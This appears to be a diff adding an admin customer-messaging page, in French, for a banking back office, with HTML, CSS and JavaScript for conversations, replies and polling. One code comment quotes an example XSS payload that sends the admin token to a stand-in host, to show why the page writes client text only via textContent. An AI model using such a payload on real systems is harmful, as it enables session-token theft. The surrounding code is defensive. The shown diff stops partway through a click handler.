@@ -1,0 +1,857 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Messagerie clients — Admin EKBANKING</title>
+<link rel="stylesheet" href="/shared/theme.css" />
+<link rel="stylesheet" href="/shared/messagerie.css" />
+<link rel="stylesheet" href="style.css" />
+<script src="/shared/site-config.js" defer></script>
+<script src="/shared/icons.js"></script>
+<style>
+  /* ------------------------------------------------------------------
+     Complément local. Le fil, les bulles et la liste des conversations
+     vivent dans /shared/messagerie.css, partagé avec l'espace client :
+     on ne pose ici que la charnière propre au back-office.
+     ------------------------------------------------------------------ */
+  .fil-tete-client { display: flex; align-items: center; gap: var(--ek-sp-3); min-width: 0; }
+  .fil-tete-client .ek-conv-avatar { width: 40px; height: 40px; }
+  .fil-tete-nom {
+    display: flex;
+    flex-wrap: wrap;
+    align-items: baseline;
+    gap: var(--ek-sp-2);
+    margin: 0;
+    font-size: var(--ek-fs-md);
+    font-weight: 600;
+  }
+  .fil-tete-sous {
+    margin: 2px 0 0;
+    overflow: hidden;
+    text-overflow: ellipsis;
+    white-space: nowrap;
+    color: var(--ek-gray);
+    font-size: var(--ek-fs-xs);
+  }
+  .fil-tete-actions {
+    display: flex;
+    flex: none;
+    flex-wrap: wrap;
+    align-items: center;
+    gap: var(--ek-sp-2);
+  }
+  .fil-tete-actions .btn,
+  .fil-tete-actions button { padding: 7px 15px; font-size: var(--ek-fs-xs); }
+
+  /* Rien de sélectionné : le volet de droite n'est pas vide, il explique. */
+  .fil-attente {
+    display: flex;
+    flex: 1 1 auto;
+    align-items: center;
+    justify-content: center;
+    padding: var(--ek-sp-6) var(--ek-sp-5);
+    text-align: center;
+  }
+  /* `display: flex` ci-dessus est une déclaration d'AUTEUR : elle l'emporte
+     sur le `[hidden] { display: none }` de la feuille du navigateur. Sans
+     cette ligne, le texte d'accueil resterait affiché SOUS le fil dès qu'une
+     conversation s'ouvre. Même piège que .ek-msg-action (messagerie.css §1). */
+  .fil-attente[hidden] { display: none; }
+  .fil-attente p { max-width: 44ch; margin: 0; color: var(--ek-gray); font-size: var(--ek-fs-sm); }
+
+  /* Le filtre et la recherche partagent une ligne dans l'en-tête du volet. */
+  .conv-outils { display: flex; gap: var(--ek-sp-2); }
+  .conv-outils select { flex: none; width: auto; margin: 0; }
+  .conv-outils input { flex: 1 1 auto; min-width: 0; margin: 0; }
+
+  /* ------------------------------------------------------------------
+     TÉLÉPHONE — l'en-tête du fil passe sur DEUX lignes.
+     L'identité du titulaire et ses trois commandes ne tiennent pas côte à
+     côte sous 720 px : côte à côte, le nom se replie par-dessus les boutons.
+     Chacun prend donc sa ligne, et les commandes s'alignent à gauche, dans
+     l'ordre où on les cherche.
+     ------------------------------------------------------------------ */
+  @media (max-width: 720px) {
+    .fil-tete-client { flex: 1 1 100%; }
+    .fil-tete-actions { flex: 1 1 100%; justify-content: flex-start; }
+    .fil-tete-nom { font-size: var(--ek-fs-base); }
+  }
+
+  @media (max-width: 520px) {
+    .conv-outils { flex-direction: column; }
+    .conv-outils select { width: 100%; }
+  }
+</style>
+</head>
+<body class="admin">
+  <div class="topbar">
+    <a href="dashboard.html" class="brand" data-ek="brand"><img data-ek="logo" alt="" aria-hidden="true" style="display:none" />EK<span>BANKING</span><small>ADMIN</small></a>
+    <div class="nav" id="nav"></div>
+  </div>
+
+  <div class="container">
+    <div class="section-title">
+      <h1>Messagerie clients</h1>
+      <span class="hint" style="margin:0;">Un fil par titulaire — la réponse part au nom de la banque, signée du conseiller qui l'écrit</span>
+    </div>
+
+    <div id="msg" class="msg" role="status" aria-live="polite" style="display:none;"></div>
+
+    <div class="ek-msg-layout" id="layout" data-ek-vue="liste">
+
+      <!-- ══════ VOLET GAUCHE : la corbeille ══════ -->
+      <div class="card ek-msg-volet ek-msg-volet--liste">
+        <div class="ek-msg-volet-tete">
+          <div style="min-width:0;">
+            <h2>Conversations</h2>
+            <!-- data-aide="non" : résumé vivant, réécrit par le script. -->
+            <p class="ek-msg-sous" id="liste-resume" data-aide="non">Chargement…</p>
+          </div>
+          <button type="button" class="secondary" id="recharger" style="padding:7px 14px;font-size:var(--ek-fs-xs);">
+            Actualiser
+          </button>
+        </div>
+
+        <div class="ek-conv-filtre">
+          <div class="conv-outils">
+            <label for="filtre-statut" class="visually-hidden">Filtrer par état de la conversation</label>
+            <select id="filtre-statut">
+              <option value="">En cours</option>
+              <option value="nonlus">Non lues</option>
+              <option value="classees">Classées</option>
+              <option value="toutes">Toutes</option>
+            </select>
+            <label for="recherche" class="visually-hidden">Rechercher un client par nom ou numéro client</label>
+            <input type="search" id="recherche" placeholder="Nom ou n° client…" autocomplete="off" />
+          </div>
+        </div>
+
+        <ul class="ek-conv-liste" id="conversations">
+          <li><p class="empty" data-aide="non" style="padding:var(--ek-sp-5) var(--ek-sp-4);">Chargement des conversations…</p></li>
+        </ul>
+      </div>
+
+      <!-- ══════ VOLET DROIT : le fil ══════ -->
+      <div class="card ek-msg-volet ek-msg-volet--fil" id="volet-fil">
+        <div class="ek-msg-volet-tete">
+          <div class="fil-tete-client" id="fil-tete-client">
+            <div style="min-width:0;">
+              <p class="fil-tete-nom" id="fil-nom">Aucune conversation ouverte</p>
+              <p class="fil-tete-sous" id="fil-sous" data-aide="non">Choisissez un client dans la colonne de gauche.</p>
+            </div>
+          </div>
+          <div class="fil-tete-actions">
+            <!-- `ek-msg-action` est OBLIGATOIRE partout où `hidden` pilote
+                 l'affichage : le thème donne `display: inline-flex` aux
+                 boutons et aux `.btn`, ce qui neutralise l'attribut (voir
+                 shared/messagerie.css §1). -->
+            <button type="button" class="secondary ek-msg-retour" id="retour-liste">&larr; Liste</button>
+            <button type="button" class="secondary ek-msg-action" id="plus-anciens" hidden>Plus anciens</button>
+            <button type="button" class="secondary ek-msg-action" id="classer" hidden>Classer</button>
+            <a class="btn secondary ek-msg-action" id="lien-fiche" href="clients.html" hidden>Fiche client</a>
+          </div>
+        </div>
+
+        <!-- Remplacé par le fil dès qu'une conversation est ouverte. -->
+        <div class="fil-attente" id="fil-attente">
+          <p data-aide="non">
+            Les messages écrits par les titulaires arrivent ici. Ouvrez une
+            conversation à gauche pour la lire et y répondre — ou partez d'une
+            fiche client, dont le bouton « Messagerie du client » ouvre le fil
+            même si le titulaire n'a encore rien écrit.
+          </p>
+        </div>
+        <div id="fil" hidden></div>
+
+        <form class="ek-compose" id="compose" hidden novalidate>
+          <label for="reponse" class="visually-hidden">Votre réponse au client</label>
+          <div class="ek-compose-ligne">
+            <textarea
+              id="reponse"
+              name="reponse"
+              rows="2"
+              maxlength="4000"
+              placeholder="Répondre au client…"
+              aria-describedby="compose-aide"
+            ></textarea>
+            <!-- Libellé dans son propre <span> : le bouton reçoit un SVG en
+                 premier enfant (shared/icons.js), et réécrire son textContent
+                 pendant l'envoi l'effacerait définitivement. -->
+            <button type="submit" class="ek-compose-envoyer" id="envoyer" data-icon="transfer"><span id="envoyer-libelle">Répondre</span></button>
+          </div>
+          <div class="ek-compose-pied">
+            <p class="hint" id="compose-aide" style="margin:0;">
+              Ctrl + Entrée envoie. Votre nom est joint au message et reste
+              visible par le client. Ne jamais demander ici un mot de passe, un
+              code à six chiffres ni un numéro de carte complet : c'est
+              exactement ce qu'imite une tentative d'hameçonnage.
+            </p>
+            <p class="ek-compose-compteur" id="compteur" data-aide="non" aria-hidden="true">0 / 4000</p>
+          </div>
+          <!-- Réponse à l'action : role="status" + .msg — jamais replié
+               derrière le « ? » (shared/aide.js, catégorie 1). -->
+          <div id="envoi-msg" class="msg" role="status" aria-live="polite" style="display:none;"></div>
+        </form>
+      </div>
+
+    </div>
+  </div>
+
+  <script src="app.js"></script>
+  <!-- Moteur de rendu du fil, partagé avec l'espace client. Sans defer : le
+       script inline plus bas s'en sert immédiatement. -->
+  <script src="/shared/messagerie.js"></script>
+<!-- Replie la barre derriere un bouton a trois traits sous 900px. `defer` : le
+     module s execute apres renderNav(), donc sur une barre deja construite. -->
+<script src="/shared/mobile-nav.js" defer></script>
+  <script>
+  /* ======================================================================
+     MESSAGERIE CLIENTS — BACK-OFFICE
+
+     ── RÈGLE C, ET C'EST ICI QU'ELLE SE JOUE ─────────────────────────────
+     Le corps d'un message est écrit PAR UN CLIENT et lu PAR CETTE PAGE.
+     Aucune donnée d'API n'est insérée avec innerHTML : ni le corps, ni
+     l'aperçu de la corbeille, ni le nom du titulaire, ni le texte d'une
+     erreur serveur. Tout passe par createElement + textContent — le fil et
+     la liste par shared/messagerie.js, le reste par la fonction texte()
+     ci-dessous, qui est le SEUL chemin d'écriture de données dans ce
+     fichier. Un client qui écrirait
+
+         <img src=x onerror="fetch('//ailleurs/'+localStorage.ek_admin_token)">
+
+     verrait ce texte s'afficher tel quel dans le fil du conseiller :
+     soixante-douze caractères, aucune exécution, aucun jeton volé.
+
+     ⚠️ admin-panel/app.js construit sa barre de navigation en innerHTML avec
+     esc(). Ce fichier ne suit PAS ce patron — il n'y a ici aucun gabarit de
+     chaîne, donc aucune occasion d'oublier un esc().
+
+     ── CONFIDENTIALITÉ ───────────────────────────────────────────────────
+     Le cloisonnement entre clients est tenu PAR LE SERVEUR, et il l'est par
+     construction : les routes du titulaire n'acceptent aucun identifiant, le
+     fil se déduit du jeton (backend/src/routes/messages.ts, Conversation.userId
+     est @unique). Un administrateur, lui, est légitimement habilité à lire
+     tous les fils — c'est son métier. Cet écran désigne donc un fil par
+     l'identifiant du CLIENT, jamais par celui de la conversation : un seul
+     axe de navigation, le même que la fiche client.
+
+     ── BUDGET DE REQUÊTES ────────────────────────────────────────────────
+     300 req/min par IP sur /api/ (backend/src/server.ts), partagées avec le
+     reste du back-office et avec tout ce qui sort de la même adresse.
+     Corbeille : 30 s → 2 req/min. Fil ouvert : 10 s → 6 req/min. Onglet en
+     arrière-plan : sondage ARRÊTÉ, rattrapage immédiat au retour. Un poste de
+     conseiller, messagerie ouverte, coûte 8 req/min — 2,7 % du budget.
+     Chiffrage complet dans shared/messagerie.js §5 et dans l'en-tête de
+     backend/src/routes/messages.ts.
+     ====================================================================== */
+  (function () {
+    "use strict";
+
+    requireAuth();
+    renderNav("messages.html");
+
+    /* ------------------------------------------------------------------
+       LE CONTRAT, EN UN SEUL ENDROIT
+       (backend/src/routes/messages.ts, adminMessageRoutes)
+
+         GET  /api/admin/messages?filtre=            → { conversations, totalNonLus,
+                                                         conversationsNonLues }
+         GET  /api/admin/users/:id/messages          → { client, conversation, messages,
+                                                         incrementiel, plusAnciens,
+                                                         maxCaracteres }
+              …?apres=<seq>  la suite du fil   ·  …?avant=<seq>  les précédents
+         POST /api/admin/users/:id/messages { corps }        → 201 { message, conversation }
+         POST /api/admin/users/:id/messages/read             → { ok, marques }
+         POST /api/admin/users/:id/messages/status { statut } → { ok, statut, message }
+
+       Un message : { id, seq, auteur: "CLIENT"|"BANQUE", auteurNom, corps,
+                      envoyeAt, luAt }.
+       ------------------------------------------------------------------ */
+    var ROUTES = {
+      corbeille: function (filtre) {
+        return "/api/admin/messages" + (filtre ? "?filtre=" + encodeURIComponent(filtre) : "");
+      },
+      fil: function (clientId) { return "/api/admin/users/" + encodeURIComponent(clientId) + "/messages"; },
+      lu: function (clientId) { return "/api/admin/users/" + encodeURIComponent(clientId) + "/messages/read"; },
+      statut: function (clientId) { return "/api/admin/users/" + encodeURIComponent(clientId) + "/messages/status"; },
+    };
+
+    var MAX = (window.EKMessagerie && window.EKMessagerie.MAX_CARACTERES) || 4000;
+
+    var layout = document.getElementById("layout");
+    var msgEl = document.getElementById("msg");
+    var listeEl = document.getElementById("conversations");
+    var resumeEl = document.getElementById("liste-resume");
+    var rechercheEl = document.getElementById("recherche");
+    var filtreEl = document.getElementById("filtre-statut");
+    var rechargerBtn = document.getElementById("recharger");
+
+    var teteEl = document.getElementById("fil-tete-client");
+    var attenteEl = document.getElementById("fil-attente");
+    var filEl = document.getElementById("fil");
+    var nomEl = document.getElementById("fil-nom");
+    var sousEl = document.getElementById("fil-sous");
+    var ficheEl = document.getElementById("lien-fiche");
+    var retourBtn = document.getElementById("retour-liste");
+    var plusAnciensBtn = document.getElementById("plus-anciens");
+    var classerBtn = document.getElementById("classer");
+
+    var form = document.getElementById("compose");
+    var champ = document.getElementById("reponse");
+    var bouton = document.getElementById("envoyer");
+    var boutonLibelle = document.getElementById("envoyer-libelle");
+    var envoiMsgEl = document.getElementById("envoi-msg");
+    var compteurEl = document.getElementById("compteur");
+
+    var conversations = [];      // corbeille, telle que servie par l'API
+    var clientId = null;         // identifiant du titulaire dont le fil est ouvert
+    var clientNom = "";
+    var statutFil = null;        // "OPEN" | "CLOSED" | null
+    var filExiste = false;
+    var fil = null;              // instance de EKMessagerie.creerFil
+    var envoiEnCours = false;
+
+    /* ------------------------------------------------------------------
+       GARDE D'IDENTITÉ (règle B — confidentialité)
+
+       Deux substitutions peuvent mêler deux correspondances à l'écran :
+
+         1. le conseiller CHANGE DE FIL pendant un aller-retour — déjà couvert
+            plus bas par la comparaison `clientId !== id` de rafraichirFil() ;
+         2. le JETON D'ADMINISTRATEUR est remplacé sous la page, par exemple
+            quand un second employé se connecte dans un autre onglet du même
+            poste. Le sondage repartirait alors sous une autre identité et
+            continuerait de peindre dans le fil déjà rendu.
+
+       Le cas 2 est celui que couvre cette garde. Même mécanique que dans
+       l'espace client (shared/messagerie.js §5) : on recharge plutôt que de
+       fusionner. Le back-office d'un poste partagé est exactement l'endroit
+       où deux sessions se succèdent sans que la page bouge.
+       ------------------------------------------------------------------ */
+    var garde = EKMessagerie.creerGardeIdentite({
+      cleJeton: "ek_admin_token",
+      cleProfil: "ek_admin_user",
+    });
+
+    /* ------------------------------------------------------------------
+       Outils. texte() est le SEUL chemin d'écriture de données dans le DOM.
+       ------------------------------------------------------------------ */
+    function texte(node, valeur) {
+      node.textContent = valeur === undefined || valeur === null ? "" : String(valeur);
+    }
+
+    function errText(err) {
+      var m = err && err.message ? String(err.message) : "";
+      if (!m || m === "[object Object]" || m === "undefined") return "Le serveur a refusé la demande.";
+      return m;
+    }
+
+    function flash(t, type) { showMsg(msgEl, t, type || "info"); }
+
+    /* ------------------------------------------------------------------
+       LA CORBEILLE
+       ------------------------------------------------------------------ */
+    function filtrer(liste) {
+      var q = rechercheEl.value.trim().toLowerCase();
+      if (!q) return liste;
+      return liste.filter(function (conv) {
+        return [conv.client, conv.customerNumber].some(function (v) {
+          return v && String(v).toLowerCase().indexOf(q) >= 0;
+        });
+      });
+    }
+
+    /** Badge « Classée » posé dans la liste. Libellé écrit ici, pas reçu. */
+    function marqueurStatut(conv) {
+      if (conv.statut !== "CLOSED") return null;
+      var b = document.createElement("span");
+      b.className = "badge";
+      b.style.flex = "none";
+      texte(b, "Classée");
+      return b;
+    }
+
+    function majResume(affichees, totaux) {
+      var total = conversations.length;
+      if (!total) {
+        texte(resumeEl, filtreEl.value === "classees"
+          ? "Aucune conversation classée."
+          : "Aucune conversation à traiter.");
+        return;
+      }
+      var phrase = total + " conversation" + (total > 1 ? "s" : "");
+      if (affichees !== total) phrase += " · " + affichees + " affichée" + (affichees > 1 ? "s" : "");
+      var n = totaux && Number(totaux.totalNonLus) || 0;
+      if (n > 0) phrase += " · " + n + " message" + (n > 1 ? "s" : "") + " en attente";
+      texte(resumeEl, phrase + ".");
+    }
+
+    var derniersTotaux = null;
+
+    function rendreListe() {
+      var affichees = filtrer(conversations);
+      EKMessagerie.rendreConversations(listeEl, affichees, {
+        cleDe: function (c) { return c.userId; },
+        selectionne: clientId,
+        lireNom: function (c) { return c.client; },
+        marqueur: marqueurStatut,
+        texteVide: rechercheEl.value.trim()
+          ? "Aucune conversation ne correspond à cette recherche."
+          : "Aucun client ne vous a écrit pour l'instant. Vous pouvez toujours ouvrir un fil depuis une fiche client.",
+        surChoix: function (conv) { ouvrir(conv.userId, conv.client); },
+      });
+      majResume(affichees.length, derniersTotaux);
+    }
+
+    function chargerListe() {
+      return api(ROUTES.corbeille(filtreEl.value)).then(function (charge) {
+        conversations = EKMessagerie.extraireListe(charge);
+        derniersTotaux = charge || null;
+        rendreListe();
+        /* La pastille de la barre suit la corbeille SANS appel supplémentaire :
+           `totalNonLus` voyage déjà dans cette réponse, et il porte sur TOUTE
+           la table — pas sur la page filtrée. Redemander /messages/count
+           doublerait le coût de cet écran pour peindre un point rouge. */
+        if (typeof setAdminMessagesBadge === "function") setAdminMessagesBadge(charge && charge.totalNonLus);
+        return charge;
+      }, function (err) {
+        if (!conversations.length) {
+          var li = document.createElement("li");
+          var bloc = document.createElement("div");
+          bloc.className = "msg error";
+          bloc.setAttribute("role", "alert");
+          bloc.style.margin = "var(--ek-sp-4)";
+          texte(bloc, errText(err));
+          li.appendChild(bloc);
+          listeEl.replaceChildren(li);
+          texte(resumeEl, "Liste indisponible.");
+        }
+        throw err;
+      });
+    }
+
+    /* ------------------------------------------------------------------
+       EN-TÊTE DU FIL
+       ------------------------------------------------------------------ */
+    function poserAvatar(nom) {
+      var ancien = teteEl.querySelector(".ek-conv-avatar");
+      if (ancien) ancien.remove();
+      var avatar = document.createElement("span");
+      avatar.className = "ek-conv-avatar";
+      avatar.setAttribute("aria-hidden", "true");
+      texte(avatar, EKMessagerie.initiales(nom));
+      teteEl.insertBefore(avatar, teteEl.firstChild);
+    }
+
+    /**
+     * Nom du titulaire + badge « Classée » s'il y a lieu.
+     *
+     * Appelée à CHAQUE changement d'état, pas seulement au chargement : sans
+     * cela, un conseiller qui classe une conversation voyait le bouton passer
+     * à « Rouvrir » mais l'en-tête continuer d'affirmer que le fil est ouvert.
+     *
+     * Le nom et le badge sont DEUX nœuds distincts, posés en textContent :
+     * rien n'est concaténé dans une chaîne de balisage.
+     */
+    function majTitreFil() {
+      nomEl.replaceChildren();
+      var nomNode = document.createElement("span");
+      texte(nomNode, clientNom);
+      nomEl.appendChild(nomNode);
+
+      if (statutFil === "CLOSED") {
+        var badge = document.createElement("span");
+        badge.className = "badge";
+        texte(badge, "Classée");
+        nomEl.appendChild(badge);
+      }
+    }
+
+    function majEnTete(client, conversation) {
+      clientNom = (client && client.nom) || "Client";
+      statutFil = conversation && conversation.existe ? conversation.statut : null;
+      filExiste = !!(conversation && conversation.existe);
+      majTitreFil();
+
+      var bouts = [];
+      if (client && client.customerNumber) bouts.push("n° client " + client.customerNumber);
+      if (conversation && conversation.dernierMessageAt) {
+        bouts.push("dernier message " + EKMessagerie.horodatageComplet(conversation.dernierMessageAt));
+      }
+      texte(sousEl, bouts.join(" · ") || "Aucun échange pour l'instant.");
+
+      /* Les bulles du titulaire portent son nom, pas l'étiquette « CLIENT » :
+         un conseiller qui traite dix fils dans la journée doit voir à qui il
+         parle sans remonter à l'en-tête. */
+      if (fil) fil.renommerEux(clientNom);
+
+      poserAvatar(clientNom);
+
+      ficheEl.href = "client.html?id=" + encodeURIComponent(clientId);
+      ficheEl.hidden = false;
+
+      classerBtn.hidden = !filExiste;
+      texte(classerBtn, statutFil === "CLOSED" ? "Rouvrir" : "Classer");
+    }
+
+    /* ------------------------------------------------------------------
+       OUVERTURE D'UN FIL
+       ------------------------------------------------------------------ */
+    function ouvrir(idClient, nomConnu) {
+      if (!idClient) return;
+      var change = String(idClient) !== String(clientId);
+      clientId = String(idClient);
+
+      /* Le fil ouvert vit dans l'URL : le conseiller peut recharger, mettre en
+         favori, coller le lien dans une note interne. replaceState et non
+         pushState — dix conversations lues ne doivent pas devenir dix retours
+         en arrière. */
+      try {
+        var u = new URL(window.location.href);
+        u.searchParams.set("client", clientId);
+        window.history.replaceState(null, "", u.toString());
+      } catch (e) { /* sans conséquence */ }
+
+      attenteEl.hidden = true;
+      filEl.hidden = false;
+      form.hidden = false;
+      layout.setAttribute("data-ek-vue", "fil");
+      showMsg(envoiMsgEl, "", "info");
+      plusAnciensBtn.hidden = true;
+
+      if (change || !fil) {
+        /* Le nom vient de la corbeille quand on clique une ligne ; il manque
+           quand on arrive par un lien profond depuis une fiche client. Dans ce
+           cas les bulles portent « Client » le temps d'un aller-retour, puis
+           majEnTete() les renomme (fil.renommerEux) — on n'attend pas la
+           réponse du serveur pour afficher quelque chose de lisible. */
+        fil = EKMessagerie.creerFil(filEl, {
+          monCote: "ADMIN",
+          libelleMoi: "Banque",
+          libelleEux: nomConnu || "Client",
+          libelleFil: "Conversation avec " + (nomConnu || "le client"),
+        });
+        fil.montrerChargement("Chargement de la conversation…");
+        texte(nomEl, nomConnu || "Chargement…");
+        texte(sousEl, "");
+      }
+
+      rendreListe();
+      sondageFil.arreter();
+
+      rafraichirFil(true).then(function () {
+        if (fil && !fil.taille()) {
+          fil.montrerVide(
+            "Aucun message pour l'instant",
+            "Ce titulaire n'a encore rien écrit, et rien ne lui a été écrit. Vous pouvez ouvrir l'échange ci-dessous : votre message apparaîtra dans sa messagerie sécurisée, et il en sera averti par une notification.",
+            "mail"
+          );
+        }
+        /* Pas de marquerLu() ici : rafraichirFil() l'a déclenché si des
+           messages sont arrivés. Un fil vide n'a rien à marquer. */
+        sondageFil.demarrer();
+      }, function (err) {
+        if (fil) fil.montrerErreur(errText(err) + " Réessayez dans quelques instants.");
+        texte(nomEl, "Conversation indisponible");
+        texte(sousEl, "");
+        sondageFil.demarrer();
+      });
+
+      try { champ.focus(); } catch (e) { /* ignoré */ }
+    }
+
+    function rafraichirFil(complet) {
+      if (!clientId || !fil) return Promise.resolve(0);
+      var id = clientId;
+      /* Curseur = NUMÉRO D'ORDRE (entier). `0` est valide : on teste null. */
+      var curseur = complet ? null : fil.curseur();
+      var url = ROUTES.fil(id) + (curseur === null || curseur === undefined
+        ? "" : "?apres=" + encodeURIComponent(String(curseur)));
+
+      return api(url).then(function (charge) {
+        /* Le conseiller a pu changer de fil pendant l'aller-retour : on jette
+           une réponse qui ne concerne plus le fil affiché, sinon les messages
+           d'un client atterrissent dans la conversation d'un autre. */
+        if (!clientId || String(clientId) !== String(id) || !fil) return 0;
+        /* …et le jeton d'administrateur n'a pas changé sous la page. */
+        if (!garde.intacte()) return 0;
+
+        if (charge && Number(charge.maxCaracteres) > 0 && Number(charge.maxCaracteres) !== MAX) {
+          MAX = Number(charge.maxCaracteres);
+          champ.setAttribute("maxlength", String(MAX));
+          majCompteur();
+        }
+
+        if (charge && !charge.incrementiel) {
+          majEnTete(charge.client, charge.conversation);
+          plusAnciensBtn.hidden = !charge.plusAnciens;
+        } else if (charge && charge.conversation) {
+          statutFil = charge.conversation.existe ? charge.conversation.statut : statutFil;
+        }
+
+        var ajoutes = fil.ajouter(EKMessagerie.extraireListe(charge));
+        if (ajoutes && !document.hidden) marquerLu(id);
+        return ajoutes;
+      });
+    }
+
+    /** Best-effort : un échec de marquage ne casse rien à l'écran. */
+    function marquerLu(id) {
+      api(ROUTES.lu(id), { method: "POST" }).then(function () {
+        /* Décompte LOCAL, sans second appel : on retire de la pastille ce que
+           ce fil comptait, la corbeille resynchronisera au prochain tour
+           (30 s). Une pastille en avance d'une demi-minute vaut mieux qu'une
+           requête de plus toutes les fois qu'un conseiller ouvre un fil. */
+        var retire = 0;
+        for (var i = 0; i < conversations.length; i++) {
+          if (String(conversations[i].userId) !== String(id)) continue;
+          retire = Number(conversations[i].nonLus) || 0;
+          conversations[i].nonLus = 0;
+        }
+        if (derniersTotaux) {
+          derniersTotaux.totalNonLus = Math.max(0, (Number(derniersTotaux.totalNonLus) || 0) - retire);
+          if (typeof setAdminMessagesBadge === "function") setAdminMessagesBadge(derniersTotaux.totalNonLus);
+        }
+        rendreListe();
+      }, function () { /* silencieux */ });
+    }
+
+    /* ------------------------------------------------------------------
+       SONDAGES — chiffrage dans shared/messagerie.js §5
+       ------------------------------------------------------------------ */
+    var sondageFil = EKMessagerie.creerSondage({
+      intervalle: 10000,
+      intervalleLent: 30000,
+      seuilInactivite: 5 * 60 * 1000,
+      garde: garde,
+      tache: function () { return rafraichirFil(!fil || !fil.taille()); },
+    });
+
+    var sondageListe = EKMessagerie.creerSondage({
+      intervalle: 30000,
+      intervalleLent: 60000,
+      seuilInactivite: 10 * 60 * 1000,
+      /* La corbeille porte les noms des titulaires et l'extrait de leur dernier
+         message : elle n'a pas moins besoin de la garde que le fil. */
+      garde: garde,
+      tache: function () {
+        return chargerListe().then(function (charge) {
+          /* Le sondage n'accélère que si quelque chose attend : sans cela il
+             resterait à sa cadence rapide toute la journée. */
+          return charge && Number(charge.totalNonLus) > 0 ? 1 : 0;
+        }, function () { return 0; });
+      },
+    });
+
+    /* ------------------------------------------------------------------
+       RÉDACTION
+       ------------------------------------------------------------------ */
+    var ajusterHauteur = EKMessagerie.autoTaille(champ);
+
+    function majCompteur() {
+      var n = champ.value.length;
+      texte(compteurEl, n + " / " + MAX);
+      compteurEl.classList.toggle("est-limite", n > MAX - 100);
+    }
+    champ.addEventListener("input", majCompteur);
+    majCompteur();
+
+    /* Ctrl+Entrée envoie ; Entrée seule reste un retour à la ligne. L'inverse
+       ferait partir une réponse à moitié écrite dès que le conseiller structure
+       son message — et la banque n'a pas de bouton « annuler l'envoi ». */
+    champ.addEventListener("keydown", function (e) {
+      if (e.key === "Enter" && (e.ctrlKey || e.metaKey)) {
+        e.preventDefault();
+        if (typeof form.requestSubmit === "function") form.requestSubmit();
+        else form.dispatchEvent(new Event("submit", { cancelable: true }));
+      }
+    });
+
+    form.addEventListener("submit", function (e) {
+      e.preventDefault();
+      if (envoiEnCours || !clientId || !fil) return;
+
+      var valeur = champ.value.replace(/\s+$/, "");
+      if (!valeur.trim()) {
+        showMsg(envoiMsgEl, "Écrivez d'abord votre réponse.", "error");
+        champ.focus();
+        return;
+      }
+      if (valeur.length > MAX) {
+        showMsg(envoiMsgEl, "Réponse trop longue : " + valeur.length + " caractères pour " + MAX + " autorisés. Découpez-la en deux envois.", "error");
+        return;
+      }
+
+      var id = clientId;
+      envoiEnCours = true;
+      bouton.disabled = true;
+      var libelleInitial = boutonLibelle.textContent;
+      texte(boutonLibelle, "Envoi…");
+      showMsg(envoiMsgEl, "", "info");
+
+      /* Bulle provisoire : le conseiller voit son texte partir plutôt qu'un
+         champ qui se vide dans le silence. */
+      var retirerProvisoire = fil.enAttente(valeur);
+
+      api(ROUTES.fil(id), { method: "POST", body: { corps: valeur } }).then(function (reponse) {
+        retirerProvisoire();
+        if (!clientId || String(clientId) !== String(id) || !fil) return;
+        if (!garde.intacte()) return;
+
+        /* Le serveur répond 201 { message, conversation } : on affiche ce
+           qu'il a enregistré — son numéro d'ordre et son horodatage —, jamais
+           la copie locale, qui ferait reculer le curseur du sondage. */
+        var liste = reponse && reponse.message ? [reponse.message] : EKMessagerie.extraireListe(reponse);
+        if (liste.length) fil.ajouter(liste);
+
+        /* Répondre CRÉE le fil s'il n'existait pas, et le ROUVRE s'il était
+           classé (backend/src/routes/messages.ts) : l'en-tête et le bouton
+           doivent suivre, sinon l'écran contredit ce que le serveur a fait. */
+        if (reponse && reponse.conversation) {
+          filExiste = true;
+          statutFil = reponse.conversation.statut || "OPEN";
+          classerBtn.hidden = false;
+          texte(classerBtn, statutFil === "CLOSED" ? "Rouvrir" : "Classer");
+          majTitreFil();
+        }
+
+        champ.value = "";
+        majCompteur();
+        if (ajusterHauteur) ajusterHauteur();
+        showMsg(envoiMsgEl, "Réponse envoyée. Le client en est averti dans son espace.", "success");
+
+        sondageFil.reveiller();
+        if (!liste.length) sondageFil.maintenant();
+        sondageListe.maintenant();
+      }, function (err) {
+        retirerProvisoire();
+        /* Le texte reste dans le champ : un échec réseau ne fait pas perdre
+           une réponse que le conseiller vient d'écrire. */
+        showMsg(envoiMsgEl, errText(err) + " Votre texte est conservé : réessayez.", "error");
+      }).then(function () {
+        envoiEnCours = false;
+        bouton.disabled = false;
+        texte(boutonLibelle, libelleInitial);
+        try { champ.focus(); } catch (e) { /* ignoré */ }
+      });
+    });
+
+    /* ------------------------------------------------------------------
+       CLASSER / ROUVRIR
+       « Classé » sort le fil de la corbeille par défaut — ce n'est PAS une
+       porte fermée : le client peut toujours écrire, et son message rouvre le
+       fil (backend/src/routes/messages.ts). Le libellé du retour le dit, pour
+       qu'aucun conseiller ne croie avoir coupé le contact.
+       ------------------------------------------------------------------ */
+    classerBtn.addEventListener("click", function () {
+      if (!clientId || !filExiste) return;
+      var vers = statutFil === "CLOSED" ? "OPEN" : "CLOSED";
+      var id = clientId;
+
+      classerBtn.disabled = true;
+      api(ROUTES.statut(id), { method: "POST", body: { statut: vers } }).then(function (r) {
+        if (String(clientId) === String(id)) {
+          statutFil = (r && r.statut) || vers;
+          texte(classerBtn, statutFil === "CLOSED" ? "Rouvrir" : "Classer");
+          majTitreFil();
+        }
+        flash((r && r.message) || "État de la conversation modifié.", "success");
+        chargerListe().catch(function () { /* la corbeille garde son état */ });
+      }, function (err) {
+        flash(errText(err), "error");
+      }).then(function () {
+        classerBtn.disabled = false;
+      });
+    });
+
+    /* ------------------------------------------------------------------
+       HISTORIQUE ANTÉRIEUR
+       ------------------------------------------------------------------ */
+    plusAnciensBtn.addEventListener("click", function () {
+      if (!fil || !clientId) return;
+      var amont = fil.curseurAmont();
+      if (amont === null || amont === undefined) return;
+      var id = clientId;
+
+      plusAnciensBtn.disabled = true;
+      var libelle = plusAnciensBtn.textContent;
+      texte(plusAnciensBtn, "Chargement…");
+
+      api(ROUTES.fil(id) + "?avant=" + encodeURIComponent(String(amont))).then(function (charge) {
+        if (String(clientId) !== String(id) || !fil) return;
+        if (!garde.intacte()) return;
+        var inseres = fil.ajouterAvant(EKMessagerie.extraireListe(charge));
+        plusAnciensBtn.hidden = !(charge && charge.plusAnciens);
+        if (!inseres) flash("Vous êtes au début de la conversation.", "info");
+      }, function (err) {
+        flash(errText(err), "error");
+      }).then(function () {
